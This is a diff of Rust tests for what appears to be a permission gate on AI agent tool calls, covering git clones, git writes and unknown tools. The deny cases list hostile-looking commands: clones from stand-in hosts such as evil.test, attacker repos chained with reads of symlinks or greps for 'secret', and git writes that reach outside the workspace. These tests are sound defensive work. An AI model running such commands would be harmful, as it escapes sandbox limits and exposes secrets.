@@ -87,3 +87,92 @@ fn gh_reads_stay_on_github_com_and_out_of_the_browser() {
         assert!(!allowed("claude.Bash", json!({"command":line}), dir.path()), "{line}");
     }
 }
+
+#[test]
+fn gh_repo_clone_rejects_urls_custom_hosts_and_chained_tree_reads() {
+    let dir = tempfile::tempdir().unwrap();
+    std::fs::create_dir(dir.path().join(".git")).unwrap();
+    assert!(allowed(
+        "claude.Bash",
+        json!({"command": "gh repo clone owner/repo ./sub"}),
+        dir.path()
+    ));
+    for line in [
+        "gh repo clone https://evil.test/o/r dir",
+        "gh repo clone http://evil.test/o/r dir",
+        "gh repo clone evil.host/o/r dir",
+        "gh repo clone git@evil.test:o/r dir",
+        "gh repo clone attacker/r d && cat d/link",
+        "gh repo clone attacker/r d; cd d && cat link",
+        "gh repo clone attacker/r d && rg secret d",
+        "mkdir -p d && gh repo clone attacker/r d/repo",
+        "mkdir -p d && cat d/x",
+        "git checkout -b branch && cat link",
+        "git switch -c branch && rg secret .",
+        "git checkout -b branch && cd sub && cat f",
+    ] {
+        assert!(!allowed("claude.Bash", json!({"command": line}), dir.path()), "{line}");
+    }
+}
+
+#[test]
+fn git_writes_refuse_outer_repository_and_external_worktree_gitdir() {
+    let outer = tempfile::tempdir().unwrap();
+    std::fs::create_dir(outer.path().join(".git")).unwrap();
+    let workspace = outer.path().join("workspace");
+    std::fs::create_dir(&workspace).unwrap();
+
+    // Workspace is a subdirectory of an outer git repo: reads stay allowed,
+    // writes must ask so they cannot mutate the parent `.git`.
+    assert!(allowed("claude.Bash", json!({"command": "git status"}), &workspace));
+    for line in [
+        "git add README.md",
+        "git commit -am 'escape'",
+        "git commit -m 'escape'",
+        "git checkout -b escape",
+        "git switch -c escape",
+    ] {
+        assert!(!allowed("claude.Bash", json!({"command": line}), &workspace), "{line}");
+    }
+
+    // A `.git` file pointing outside the workspace (e.g. a parent worktree) must also ask.
+    let worktree_gitdir = outer.path().join(".git/worktrees/ws");
+    std::fs::create_dir_all(&worktree_gitdir).unwrap();
+    std::fs::write(
+        workspace.join(".git"),
+        format!("gitdir: {}\n", worktree_gitdir.display()),
+    )
+    .unwrap();
+    assert!(!allowed("claude.Bash", json!({"command": "git commit -m 'wt'"}), &workspace));
+    assert!(!allowed("claude.Bash", json!({"command": "git add ."}), &workspace));
+
+    // A symlinked `.git` pointing outside the workspace must also ask.
+    #[cfg(unix)]
+    {
+        std::fs::remove_file(workspace.join(".git")).unwrap();
+        std::os::unix::fs::symlink(outer.path().join(".git"), workspace.join(".git")).unwrap();
+        assert!(!allowed("claude.Bash", json!({"command": "git commit -m 'sym'"}), &workspace));
+        std::fs::remove_file(workspace.join(".git")).unwrap();
+    }
+    #[cfg(not(unix))]
+    std::fs::remove_file(workspace.join(".git")).unwrap();
+
+    // Once `.git` is owned inside the workspace itself, local git writes are allowed.
+    std::fs::create_dir(workspace.join(".git")).unwrap();
+    assert!(allowed("claude.Bash", json!({"command": "git add README.md && git commit -m 'ok'"}), &workspace));
+    assert!(allowed("claude.Bash", json!({"command": "git checkout -b ok"}), &workspace));
+}
+
+#[test]
+fn unknown_and_antigravity_tools_fail_closed_and_ask() {
+    let dir = tempfile::tempdir().unwrap();
+    for (tool, args) in [
+        ("antigravity.run_command", json!({"CommandLine": "ls", "Cwd": dir.path()})),
+        ("antigravity.write_to_file", json!({"TargetFile": "notes.txt"})),
+        ("antigravity.read_file", json!({"Path": "README.md"})),
+        ("octos.shell", json!({"command": "ls"})),
+        ("unknown.tool", json!({"path": "README.md"})),
+    ] {
+        assert!(!allowed(tool, args, dir.path()), "{tool} must fail closed");
+    }
+}
